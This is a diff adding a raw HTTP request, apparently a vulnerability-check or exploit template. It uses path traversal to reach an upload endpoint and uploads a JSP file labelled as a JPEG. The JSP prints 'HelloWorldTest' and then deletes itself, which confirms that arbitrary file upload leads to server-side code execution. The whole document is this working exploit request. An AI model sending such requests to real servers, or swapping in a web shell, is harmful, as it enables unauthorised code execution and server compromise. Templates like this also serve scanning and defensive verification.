@@ -1,0 +1,19 @@
+POST /mp/initcfg/../uploadControl/uploadFile HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Windows NT 6.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: close
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundarygcflwtei
+Content-Length: 369
+
+------WebKitFormBoundarygcflwtei
+Content-Disposition: form-data; name="file"; filename="oopwxv.jsp"
+Content-Type: image/jpeg
+
+<% out.println("HelloWorldTest");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+------WebKitFormBoundarygcflwtei
+Content-Disposition: form-data; name="submit"
+
+上传
+------WebKitFormBoundarygcflwtei--
